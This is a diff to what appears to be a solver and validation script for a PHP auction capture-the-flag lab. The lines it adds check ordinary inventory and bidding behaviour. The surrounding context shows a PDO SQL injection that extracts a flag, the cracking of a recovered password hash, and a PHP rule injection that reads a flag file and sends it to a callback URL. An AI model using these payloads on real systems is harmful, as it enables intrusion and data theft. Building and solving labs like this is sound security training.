@@ -106,6 +106,24 @@ print("[1/4] Register and authenticate a normal user", flush=True)
 request("/register.php", {"username": "student", "password": "student-pass-2026"})
 login("student", "student-pass-2026")
 
+# Validate normal user-facing auction behavior on a different item so this
+# cannot alter the original Flag extraction and rule-execution target (item 1).
+empty_inventory = request("/inventory.php")
+if "Your inventory is empty." not in empty_inventory:
+    raise RuntimeError("New player inventory empty state is not displayed")
+bidding_screen = request("/bidding.php")
+if 'class="bid-form"' not in bidding_screen or "Submitting bid..." not in bidding_screen:
+    raise RuntimeError("Normal bidding form has no asynchronous user feedback")
+ordinary_bid = json.loads(request("/includes/bid_handler.php", {
+    "auction_id": "2", "bid_amount": "255"
+}))
+if not ordinary_bid.get("success"):
+    raise RuntimeError(f"Normal bid did not pass the actual auction rule: {ordinary_bid}")
+updated_screen = request("/bidding.php")
+if 'class="current-price">255</strong>' not in updated_screen:
+    raise RuntimeError("Updated real auction price is missing from the bidding page")
+print("PASS: ordinary bid updates real MySQL auction and rendered price", flush=True)
+
 print("[1/4] Extract Flag 01 through the PDO sort/user_id injection", flush=True)
 tick = chr(96)
 flag_expr = "SELECT flag AS " + tick + "'x" + tick + " FROM challenge_secrets WHERE name=0x696e76656e746f72795f6175646974"
@@ -129,6 +147,13 @@ password = next((candidate for candidate in ("password", "auctioneer", "midnight
 if password != "midnight1":
     raise RuntimeError(f"Could not recover auctioneer password from extracted hash {password_hash!r}")
 login("auctioneer", password)
+auctioneer_inventory = request("/inventory.php")
+if not ("Haunted Quill" in auctioneer_inventory and
+        "Goblet of Slight Insight" in auctioneer_inventory and
+        "<th>Quantity</th>" in auctioneer_inventory):
+    raise RuntimeError("Populated auctioneer inventory not displayed correctly")
+print("PASS: normal inventory listing reads genuine MySQL item records", flush=True)
+
 
 print("[2/4] Trigger the real Runkit rule through a bid and read Flag 02 as www-data", flush=True)
 rule = "$f=trim(file_get_contents('/opt/gavel/flags/web.txt')); file_get_contents('" + CALLBACK + "?flag='.urlencode($f)); return true;"
